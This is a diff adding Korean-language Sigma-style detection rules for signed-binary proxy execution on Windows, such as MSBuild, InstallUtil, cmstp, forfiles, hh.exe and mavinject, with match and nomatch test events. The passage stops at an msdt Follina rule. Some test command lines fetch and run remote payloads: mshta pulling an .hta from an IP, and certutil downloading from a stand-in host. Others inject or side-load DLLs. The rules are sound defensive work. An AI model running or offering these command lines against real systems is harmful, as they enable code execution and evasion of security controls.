@@ -1,0 +1,1008 @@
+# 그 밖의 서명된 Windows/.NET 도구를 이용한 대리 실행 (T1218, T1127, T1202 등)
+area: windows-lolbin-exec
+defaults:
+  logsource: {product: windows, category: process_creation}
+  tags: [attack.defense_evasion]
+lists:
+  userpaths: &userpaths ['\AppData\Local\Temp\', '\Users\Public\', '\Downloads\', '\PerfLogs\', '\Windows\Temp\', '%TEMP%', '%PUBLIC%', '\$Recycle.Bin\']
+  scriptparents: &scriptparents ['\wscript.exe', '\cscript.exe', '\mshta.exe', '\wmiprvse.exe']
+  shellkids: &shellkids ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\wscript.exe', '\cscript.exe', '\mshta.exe', '\rundll32.exe', '\regsvr32.exe']
+rules:
+  # ------------------------------------------------------------------ .NET 개발 도구
+  - key: lbe-msbuild-project-user-path
+    title: MSBuild 가 임시·공용 폴더의 프로젝트 파일 실행
+    description: .NET 빌드 도구 MSBuild 로 Temp·Public·Downloads 폴더의 프로젝트 파일을 실행한다. 프로젝트 파일 안에 숨긴 C# 코드를 컴파일 없이 바로 실행하는 공격 수법이다.
+    level: medium
+    tags: [attack.t1127.001]
+    falsepositives: [개발자가 임시 폴더에서 빌드하는 경우]
+    detection:
+      sel_img:
+        - Image|endswith: '\MSBuild.exe'
+        - OriginalFileName: MSBuild.exe
+      sel_path:
+        CommandLine|contains: *userpaths
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe', CommandLine: 'MSBuild.exe C:\Users\Public\build.xml'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\Microsoft Visual Studio\2022\Community\MSBuild\Current\Bin\MSBuild.exe', CommandLine: 'MSBuild.exe D:\src\App\App.sln /p:Configuration=Release'}}
+
+  - key: lbe-msbuild-odd-project-extension
+    title: MSBuild 가 프로젝트가 아닌 확장자 파일 실행
+    description: MSBuild 에 .xml·.txt·.dat 같은 파일을 프로젝트로 넣어 실행한다. 정상 빌드는 .sln·.csproj·.proj 등을 쓰므로 악성 코드를 숨긴 파일일 가능성이 크다.
+    level: high
+    tags: [attack.t1127.001]
+    detection:
+      sel_img:
+        - Image|endswith: '\MSBuild.exe'
+        - OriginalFileName: MSBuild.exe
+      sel_ext:
+        CommandLine|re: '(?i)\.(xml|txt|dat|tmp|log|jpg|png|csv)"?(\s|$)'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\Microsoft.NET\Framework\v4.0.30319\MSBuild.exe', CommandLine: 'C:\Windows\Microsoft.NET\Framework\v4.0.30319\MSBuild.exe C:\ProgramData\task.txt'}}
+      nomatch:
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\Microsoft.NET\Framework\v4.0.30319\MSBuild.exe', CommandLine: 'MSBuild.exe D:\src\Lib\Lib.csproj /t:Build'}}
+
+  - key: lbe-msbuild-from-script-host
+    title: 스크립트·WMI 가 MSBuild 실행
+    description: VBS/JS·mshta 스크립트나 WMI 가 MSBuild 를 실행했다. 개발자가 직접 빌드하는 경우와 달리, 악성 스크립트가 숨긴 코드를 실행하는 모습이다.
+    level: high
+    tags: [attack.t1127.001]
+    detection:
+      sel_img:
+        - Image|endswith: '\MSBuild.exe'
+        - OriginalFileName: MSBuild.exe
+      sel_parent:
+        ParentImage|endswith: *scriptparents
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe', ParentImage: 'C:\Windows\System32\wscript.exe', CommandLine: 'MSBuild.exe C:\ProgramData\a.csproj'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe', ParentImage: 'C:\Program Files\Microsoft Visual Studio\2022\Community\Common7\IDE\devenv.exe', CommandLine: 'MSBuild.exe D:\src\a.csproj'}}
+
+  - key: lbe-installutil-uninstall-logtoconsole
+    title: InstallUtil 로 DLL 의 제거 코드 실행 (/U /LogToConsole=false)
+    description: .NET 설치 도구 InstallUtil 에 /U 와 로그 숨김 옵션을 줘 DLL 안의 코드를 실행한다. 앱 차단 정책을 우회하는 대표적인 수법이다.
+    level: high
+    tags: [attack.t1218.004]
+    detection:
+      sel_img:
+        - Image|endswith: '\InstallUtil.exe'
+        - OriginalFileName: InstallUtil.exe
+      sel_log:
+        CommandLine|contains: ['logtoconsole=false', 'logfile= ', 'logfile=""']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe', CommandLine: 'InstallUtil.exe /logfile= /LogToConsole=false /U C:\Users\Public\a.dll'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe', CommandLine: 'InstallUtil.exe "C:\Program Files\Vendor\VendorService.exe"'}}
+
+  - key: lbe-installutil-user-path
+    title: InstallUtil 이 임시·공용 폴더의 파일 실행
+    description: InstallUtil 로 Temp·Public·Downloads 의 DLL/EXE 를 실행한다. 정상 서비스 설치는 보통 Program Files 경로의 파일을 쓴다.
+    level: medium
+    tags: [attack.t1218.004]
+    detection:
+      sel_img:
+        - Image|endswith: '\InstallUtil.exe'
+        - OriginalFileName: InstallUtil.exe
+      sel_path:
+        CommandLine|contains: *userpaths
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\Microsoft.NET\Framework\v4.0.30319\InstallUtil.exe', CommandLine: 'InstallUtil.exe C:\Users\kim\AppData\Local\Temp\x.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\Microsoft.NET\Framework\v4.0.30319\InstallUtil.exe', CommandLine: 'InstallUtil.exe /u "C:\Program Files\Vendor\Svc.exe"'}}
+
+  - key: lbe-regasm-regsvcs-user-path
+    title: RegAsm/RegSvcs 가 임시·공용 폴더의 DLL 실행
+    description: .NET 어셈블리 등록 도구 RegAsm·RegSvcs 로 Temp·Public·Downloads 의 DLL 을 등록한다. 등록 과정에서 DLL 안의 코드를 실행시키는 우회 수법이다.
+    level: high
+    tags: [attack.t1218.009]
+    detection:
+      sel_img:
+        - Image|endswith: ['\RegAsm.exe', '\RegSvcs.exe']
+        - OriginalFileName: ['RegAsm.exe', 'RegSvcs.exe']
+      sel_path:
+        CommandLine|contains: *userpaths
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\RegAsm.exe', CommandLine: 'RegAsm.exe /U C:\Users\Public\a.dll'}}
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\Microsoft.NET\Framework\v4.0.30319\RegSvcs.exe', CommandLine: 'RegSvcs.exe C:\Users\kim\Downloads\c.dll'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\RegAsm.exe', CommandLine: 'RegAsm.exe "C:\Program Files\Vendor\Interop.dll" /codebase'}}
+
+  - key: lbe-regasm-regsvcs-from-script
+    title: 스크립트·WMI 가 RegAsm/RegSvcs 실행
+    description: VBS/JS·mshta·WMI 가 .NET 등록 도구 RegAsm·RegSvcs 를 실행했다. 악성 스크립트가 DLL 코드를 몰래 실행하는 모습이다.
+    level: high
+    tags: [attack.t1218.009]
+    detection:
+      sel_img:
+        - Image|endswith: ['\RegAsm.exe', '\RegSvcs.exe']
+        - OriginalFileName: ['RegAsm.exe', 'RegSvcs.exe']
+      sel_parent:
+        ParentImage|endswith: *scriptparents
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\Microsoft.NET\Framework\v4.0.30319\RegSvcs.exe', ParentImage: 'C:\Windows\System32\mshta.exe', CommandLine: 'RegSvcs.exe C:\ProgramData\x.dll'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\Microsoft.NET\Framework\v4.0.30319\RegSvcs.exe', ParentImage: 'C:\Windows\System32\msiexec.exe', CommandLine: 'RegSvcs.exe "C:\Program Files\Vendor\Com.dll"'}}
+
+  - key: lbe-workflow-compiler-exec
+    title: Microsoft.Workflow.Compiler 로 코드 실행
+    description: .NET 워크플로 컴파일러에 XML 설정 파일을 넣어 임의의 C# 코드를 컴파일·실행한다. 일반 PC 에서 쓰일 일이 거의 없는 도구다.
+    level: high
+    tags: [attack.t1127]
+    detection:
+      sel_img:
+        Image|endswith: '\Microsoft.Workflow.Compiler.exe'
+      sel_args:
+        CommandLine|contains: ['.xml', '.txt', '.dat', '\Temp\', '\Public\']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Microsoft.Workflow.Compiler.exe', CommandLine: 'Microsoft.Workflow.Compiler.exe C:\Users\Public\run.xml C:\Users\Public\out.txt'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Microsoft.Workflow.Compiler.exe', CommandLine: 'Microsoft.Workflow.Compiler.exe /?'}}
+
+  - key: lbe-csi-script-user-path
+    title: C# 인터랙티브(csi/rcsi)로 임시 폴더의 스크립트 실행
+    description: Visual Studio 에 포함된 C# 스크립트 실행기 csi·rcsi 로 Temp·Public·Downloads 의 .csx 스크립트를 실행한다. 서명된 도구로 악성 코드를 실행하는 수법이다.
+    level: medium
+    tags: [attack.t1127]
+    detection:
+      sel_img:
+        Image|endswith: ['\csi.exe', '\rcsi.exe']
+      sel_path:
+        CommandLine|contains: *userpaths
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\Microsoft Visual Studio\2022\Community\MSBuild\Current\Bin\Roslyn\csi.exe', CommandLine: 'csi.exe C:\Users\kim\AppData\Local\Temp\a.csx'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\Microsoft Visual Studio\2022\Community\MSBuild\Current\Bin\Roslyn\csi.exe', CommandLine: 'csi.exe D:\src\tools\gen.csx'}}
+
+  - key: lbe-dotnet-dll-user-path
+    title: dotnet.exe 가 임시·공용 폴더의 DLL 실행
+    description: .NET 실행기 dotnet 으로 Temp·Public·Downloads 의 DLL 을 실행한다. 서명된 실행기를 이용해 악성 .NET 코드를 돌리는 방식이다.
+    level: medium
+    tags: [attack.t1218]
+    detection:
+      sel_img:
+        Image|endswith: '\dotnet.exe'
+      sel_dll:
+        CommandLine|contains: '.dll'
+      sel_path:
+        CommandLine|contains: *userpaths
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\dotnet\dotnet.exe', CommandLine: 'dotnet.exe C:\Users\Public\x.dll'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\dotnet\dotnet.exe', CommandLine: 'dotnet.exe D:\apps\api\Api.dll --urls http://localhost:5000'}}
+
+  - key: lbe-msxsl-exec
+    title: msxsl.exe 로 XSL 스크립트 실행
+    description: XSL 변환 도구 msxsl 은 XSL 파일 안의 스크립트를 실행할 수 있다. 기본 설치 도구가 아니고 업무에서 거의 쓰이지 않아 실행 자체가 의심스럽다.
+    level: high
+    tags: [attack.t1220]
+    detection:
+      sel_img:
+        Image|endswith: '\msxsl.exe'
+      sel_args:
+        CommandLine|contains: ['.xsl', '.xml', '.txt', 'http']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\Public\msxsl.exe', CommandLine: 'msxsl.exe customers.xml script.xsl'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Tools\msxsl.exe', CommandLine: 'msxsl.exe -?'}}
+
+  - key: lbe-tracker-dll-inject
+    title: Tracker.exe 로 DLL 주입 실행
+    description: Visual Studio 빌드 추적 도구 Tracker 의 /d 옵션으로 DLL 을 다른 프로그램에 넣어 실행한다. 빌드 환경 밖에서는 쓸 이유가 없다.
+    level: high
+    tags: [attack.t1127]
+    detection:
+      sel_img:
+        Image|endswith: '\tracker.exe'
+      sel_d:
+        CommandLine|contains|windash: ' -d '
+      sel_c:
+        CommandLine|contains|windash: ' -c '
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\Microsoft Visual Studio\2019\BuildTools\MSBuild\Current\Bin\Tracker.exe', CommandLine: 'Tracker.exe /d C:\Users\Public\a.dll /c C:\Windows\write.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\Microsoft Visual Studio\2019\BuildTools\MSBuild\Current\Bin\Tracker.exe', CommandLine: 'Tracker.exe /?'}}
+
+  # ------------------------------------------------------------------ cmstp / forfiles / pcalua / explorer
+  - key: lbe-cmstp-silent-inf-user-path
+    title: cmstp 로 사용자 폴더의 INF 조용히 설치
+    description: 연결 관리자 프로필 설치 도구 cmstp 가 /s 옵션으로 Temp·Public·Downloads 의 INF 를 설치한다. 조작된 INF 로 DLL 이나 스크립트를 실행하고 UAC 를 우회하는 데 쓰인다.
+    level: high
+    tags: [attack.t1218.003]
+    detection:
+      sel_img:
+        - Image|endswith: '\cmstp.exe'
+        - OriginalFileName: CMSTP.EXE
+      sel_s:
+        CommandLine|contains|windash: ' -s'
+      sel_path:
+        CommandLine|contains: ['\AppData\', '\Users\Public\', '\Downloads\', '\Temp\', '\ProgramData\', '%TEMP%', '%PUBLIC%']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmstp.exe', CommandLine: 'cmstp.exe /ni /s C:\Users\Public\x.inf'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmstp.exe', CommandLine: 'cmstp.exe /s "C:\Program Files\CorpVPN\corpvpn.inf"'}}
+
+  - key: lbe-cmstp-from-script
+    title: 스크립트·WMI 가 cmstp 실행
+    description: VBS/JS·mshta·WMI 가 VPN 프로필 설치 도구 cmstp 를 실행했다. 정상 VPN 설치와 달리 악성 INF 로 코드를 실행하려는 시도일 가능성이 크다.
+    level: high
+    tags: [attack.t1218.003]
+    detection:
+      sel_img:
+        - Image|endswith: '\cmstp.exe'
+        - OriginalFileName: CMSTP.EXE
+      sel_parent:
+        ParentImage|endswith: *scriptparents
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmstp.exe', ParentImage: 'C:\Windows\System32\cscript.exe', CommandLine: 'cmstp.exe /au C:\ProgramData\c.inf'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmstp.exe', ParentImage: 'C:\Windows\explorer.exe', CommandLine: 'cmstp.exe C:\Program Files\CorpVPN\corpvpn.inf'}}
+
+  - key: lbe-forfiles-proxy-lolbin
+    title: forfiles 로 스크립트·LOLBin 간접 실행
+    description: 파일 일괄 처리 도구 forfiles 의 /c 옵션으로 powershell·mshta·rundll32 등을 실행한다. 부모 프로세스를 forfiles 로 바꿔 탐지를 피하는 간접 실행 수법이다.
+    level: high
+    tags: [attack.t1202]
+    detection:
+      sel_img:
+        - Image|endswith: '\forfiles.exe'
+        - OriginalFileName: forfiles.exe
+      sel_c:
+        CommandLine|contains|windash: ' -c '
+      sel_tgt:
+        CommandLine|contains: ['powershell', 'pwsh', 'mshta', 'rundll32', 'regsvr32', 'wscript', 'cscript', 'certutil', 'bitsadmin', 'curl', 'http']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\forfiles.exe', CommandLine: 'forfiles /p c:\windows\system32 /m notepad.exe /c "cmd /c mshta http://198.51.100.2/a.hta"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\forfiles.exe', CommandLine: 'forfiles /p D:\backup /s /m *.bak /d -30 /c "cmd /c del @path"'}}
+
+  - key: lbe-forfiles-spawns-non-cmd
+    title: forfiles 가 cmd 가 아닌 프로그램을 직접 실행
+    description: forfiles 가 cmd 를 거치지 않고 다른 프로그램을 직접 자식으로 실행했다. 정상적인 파일 정리 작업은 대부분 cmd /c 를 쓴다.
+    level: medium
+    tags: [attack.t1202]
+    detection:
+      sel_parent:
+        ParentImage|endswith: '\forfiles.exe'
+      filter_ok:
+        Image|endswith: ['\cmd.exe', '\conhost.exe']
+      condition: sel_parent and not filter_ok
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\calc.exe', ParentImage: 'C:\Windows\System32\forfiles.exe', CommandLine: 'calc.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\Windows\System32\forfiles.exe', CommandLine: 'cmd /c del "D:\backup\old.bak"'}}
+
+  - key: lbe-pcalua-suspicious-target
+    title: 호환성 도우미(pcalua)로 의심 위치의 프로그램 실행
+    description: 프로그램 호환성 도우미 pcalua -a 로 Temp·Public·원격 공유의 프로그램이나 DLL 을 실행한다. 실행 주체를 숨기는 간접 실행 수법이다.
+    level: high
+    tags: [attack.t1202]
+    detection:
+      sel_img:
+        - Image|endswith: '\pcalua.exe'
+        - OriginalFileName: PCALUA.EXE
+      sel_a:
+        CommandLine|contains|windash: ' -a '
+      sel_tgt:
+        CommandLine|contains: ['\AppData\', '\Users\Public\', '\Temp\', '\ProgramData\', '\\\\', '.dll', '.hta', '.js', '.vbs', '.bat', '.cmd', 'powershell', 'cmd.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\pcalua.exe', CommandLine: 'pcalua.exe -a C:\Users\Public\a.exe'}}
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\pcalua.exe', CommandLine: 'pcalua.exe -a \\198.51.100.1\s\b.dll'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\pcalua.exe', CommandLine: 'pcalua.exe -a "C:\Program Files (x86)\OldApp\setup.exe" -d "C:\Program Files (x86)\OldApp"'}}
+
+  - key: lbe-explorer-root-exe-proxy
+    title: explorer.exe /root 로 프로그램 간접 실행
+    description: cmd·스크립트에서 explorer.exe /root,"프로그램.exe" 형태로 실행한다. 새 프로그램의 부모를 explorer 로 바꿔 사용자가 직접 실행한 것처럼 꾸미는 수법이다.
+    level: medium
+    tags: [attack.t1202]
+    detection:
+      sel_img:
+        - Image|endswith: '\explorer.exe'
+        - OriginalFileName: EXPLORER.EXE
+      sel_root:
+        CommandLine|contains: '/root,'
+      sel_exe:
+        CommandLine|re: '(?i)/root,\s*"?[^"]*\.(exe|bat|cmd|vbs|js|hta|ps1)'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\explorer.exe', ParentImage: 'C:\Windows\System32\cmd.exe', CommandLine: 'explorer.exe /root,"C:\Users\Public\a.exe"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\explorer.exe', CommandLine: 'explorer.exe /root,::{20D04FE0-3AEA-1069-A2D8-08002B30309D}'}}
+
+  - key: lbe-explorer-launch-from-script
+    title: 스크립트가 explorer.exe 로 실행 파일 열기
+    description: VBS/JS·mshta·cmd 스크립트가 explorer.exe 에 실행 파일 경로를 넘겨 실행시킨다. 원래 부모 프로세스를 숨기는 간접 실행 수법이다.
+    level: medium
+    tags: [attack.t1202]
+    detection:
+      sel_img:
+        - Image|endswith: '\explorer.exe'
+        - OriginalFileName: EXPLORER.EXE
+      sel_parent:
+        ParentImage|endswith: ['\wscript.exe', '\cscript.exe', '\mshta.exe', '\rundll32.exe', '\regsvr32.exe']
+      sel_exe:
+        CommandLine|re: '(?i)\.(exe|bat|cmd|vbs|js|hta|scr)"?\s*$'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\explorer.exe', ParentImage: 'C:\Windows\System32\wscript.exe', CommandLine: 'explorer.exe C:\ProgramData\upd\svc.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\explorer.exe', ParentImage: 'C:\Windows\System32\wscript.exe', CommandLine: 'explorer.exe \\fs01\share\documents'}}
+
+  # ------------------------------------------------------------------ hh / control / odbcconf / presentationhost
+  - key: lbe-hh-chm-user-path
+    title: 다운로드·임시 폴더의 도움말(CHM) 파일 열기
+    description: 도움말 뷰어 hh.exe 로 Downloads·Temp·Public 의 .chm 파일을 연다. CHM 은 열리는 순간 스크립트를 실행할 수 있어 이메일 첨부 공격에 자주 쓰인다.
+    level: medium
+    tags: [attack.t1218.001]
+    detection:
+      sel_img:
+        - Image|endswith: '\hh.exe'
+        - OriginalFileName: HH.exe
+      sel_path:
+        CommandLine|contains: ['\Downloads\', '\AppData\Local\Temp\', '\Users\Public\', '\Content.Outlook\', '\INetCache\', '%TEMP%']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\hh.exe', ParentImage: 'C:\Windows\explorer.exe', CommandLine: '"C:\Windows\hh.exe" C:\Users\kim\Downloads\급여명세서.chm'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\hh.exe', CommandLine: '"C:\Windows\hh.exe" "C:\Program Files\Vendor\Help\manual.chm"'}}
+
+  - key: lbe-hh-spawns-shell
+    title: 도움말 뷰어(hh.exe)가 명령창·스크립트 실행
+    description: hh.exe 가 cmd·powershell·mshta 같은 프로그램을 실행했다. 악성 CHM 파일 안의 스크립트가 실행된 것이다.
+    level: high
+    tags: [attack.t1218.001]
+    detection:
+      sel_parent:
+        ParentImage|endswith: '\hh.exe'
+      sel_child:
+        Image|endswith: ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\wscript.exe', '\cscript.exe', '\mshta.exe', '\rundll32.exe', '\regsvr32.exe', '\certutil.exe', '\bitsadmin.exe', '\curl.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\Windows\hh.exe', CommandLine: 'cmd.exe /c certutil -urlcache -f http://x.example.com/a a'}}
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentProcessName: 'C:\Windows\hh.exe', CommandLine: 'powershell -nop'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\Internet Explorer\iexplore.exe', ParentImage: 'C:\Windows\hh.exe', CommandLine: 'iexplore.exe https://support.example.com'}}
+
+  - key: lbe-control-cpl-user-path
+    title: control.exe 로 사용자 폴더의 제어판 항목(.cpl) 열기
+    description: 제어판 control.exe 로 Temp·Downloads·Public·AppData 의 .cpl 파일을 연다. 악성 DLL 을 제어판 항목으로 위장해 실행하는 수법이다.
+    level: medium
+    tags: [attack.t1218.002]
+    detection:
+      sel_img:
+        - Image|endswith: '\control.exe'
+        - OriginalFileName: CONTROL.EXE
+      sel_path:
+        CommandLine|contains: ['\AppData\', '\Users\Public\', '\Downloads\', '\Temp\', '\ProgramData\', '%TEMP%', '%APPDATA%']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\control.exe', CommandLine: 'control.exe C:\Users\kim\AppData\Local\Temp\x.cpl'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\control.exe', CommandLine: 'control.exe /name Microsoft.NetworkAndSharingCenter'}}
+
+  - key: lbe-control-non-cpl-file
+    title: control.exe 에 .cpl 이 아닌 파일(DLL 등) 전달
+    description: control.exe 에 .dll·.tmp·.dat 같은 파일을 넣어 실행한다. 확장자를 바꾼 악성 DLL 을 제어판 기능으로 실행하는 수법이다.
+    level: high
+    tags: [attack.t1218.002]
+    detection:
+      sel_img:
+        - Image|endswith: '\control.exe'
+        - OriginalFileName: CONTROL.EXE
+      sel_ext:
+        CommandLine|re: '(?i)\.(dll|tmp|dat|bin|txt|jpg|png|ocx)"?\s*(,|$)'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\control.exe', CommandLine: 'control.exe C:\ProgramData\lib.dll'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\control.exe', CommandLine: 'control.exe C:\Windows\System32\main.cpl,,2'}}
+
+  - key: lbe-odbcconf-regsvr-action
+    title: odbcconf 로 DLL 등록(REGSVR) 실행
+    description: ODBC 설정 도구 odbcconf 의 REGSVR 동작으로 임의 DLL 을 불러온다. 데이터베이스 드라이버 설정과 무관한 DLL 실행 우회 수법이다.
+    level: high
+    tags: [attack.t1218.008]
+    detection:
+      sel_img:
+        - Image|endswith: '\odbcconf.exe'
+        - OriginalFileName: odbcconf.exe
+      sel_cmd:
+        CommandLine|contains: 'regsvr'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\odbcconf.exe', CommandLine: 'odbcconf /a {REGSVR C:\Users\Public\a.dll}'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\odbcconf.exe', CommandLine: 'odbcconf /a {CONFIGSYSDSN "SQL Server" "DSN=Sales|Server=db01"}'}}
+
+  - key: lbe-odbcconf-response-file
+    title: odbcconf 를 응답 파일(-f .rsp)로 실행
+    description: odbcconf 에 응답 파일을 넣어 실행한다. 응답 파일 안에 DLL 로드 명령을 숨겨 실행하는 수법으로, 특히 사용자 폴더의 파일이면 의심스럽다.
+    level: medium
+    tags: [attack.t1218.008]
+    detection:
+      sel_img:
+        - Image|endswith: '\odbcconf.exe'
+        - OriginalFileName: odbcconf.exe
+      sel_f:
+        CommandLine|contains|windash: ' -f '
+      sel_path:
+        CommandLine|contains: ['\AppData\', '\Users\', '\Temp\', '\ProgramData\', '.rsp']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\odbcconf.exe', CommandLine: 'odbcconf.exe -f C:\Users\Public\x.rsp'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\odbcconf.exe', CommandLine: 'odbcconf.exe /s /a {CONFIGDSN "SQL Server" "DSN=HR"}'}}
+
+  - key: lbe-presentationhost-xbap
+    title: PresentationHost 로 의심 위치의 XBAP 앱 실행
+    description: WPF 브라우저 앱 실행기 PresentationHost 가 인터넷·Temp·Downloads 의 .xbap 를 실행한다. 거의 사용되지 않는 기술이라 악성 코드 실행 통로로 쓰일 수 있다.
+    level: medium
+    tags: [attack.t1218]
+    detection:
+      sel_img:
+        - Image|endswith: '\PresentationHost.exe'
+        - OriginalFileName: PresentationHost.exe
+      sel_path:
+        CommandLine|contains: ['http://', 'https://', '\Downloads\', '\Temp\', '\Users\Public\', '\AppData\']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\PresentationHost.exe', CommandLine: 'PresentationHost.exe C:\Users\kim\Downloads\app.xbap'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\PresentationHost.exe', CommandLine: 'PresentationHost.exe -embedding'}}
+
+  - key: lbe-mavinject-injectrunning
+    title: mavinject 로 실행 중인 프로세스에 DLL 주입
+    description: App-V 도구 mavinject 의 /INJECTRUNNING 옵션으로 다른 프로세스에 DLL 을 넣는다. 정상 App-V 환경 밖에서는 악성 코드 주입으로 봐야 한다.
+    level: high
+    tags: [attack.t1218.013, attack.t1055.001]
+    detection:
+      sel_img:
+        Image|endswith: ['\mavinject.exe', '\mavinject32.exe', '\mavinject64.exe']
+      sel_cmd:
+        CommandLine|contains: 'injectrunning'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\mavinject.exe', CommandLine: 'mavinject.exe 4412 /INJECTRUNNING C:\Users\Public\a.dll'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\mavinject.exe', CommandLine: 'mavinject.exe /?'}}
+
+  # ------------------------------------------------------------------ msdt / wmic / 기타
+  - key: lbe-msdt-pcwdiagnostic-browse
+    title: msdt 진단 도구 원격 코드 실행 형태 (PCWDiagnostic)
+    description: 문제 해결 도구 msdt 가 PCWDiagnostic 과 IT_BrowseForFile 같은 인자로 실행된다. 문서를 여는 것만으로 코드가 실행되는 Follina(CVE-2022-30190) 공격 형태다.
+    level: critical
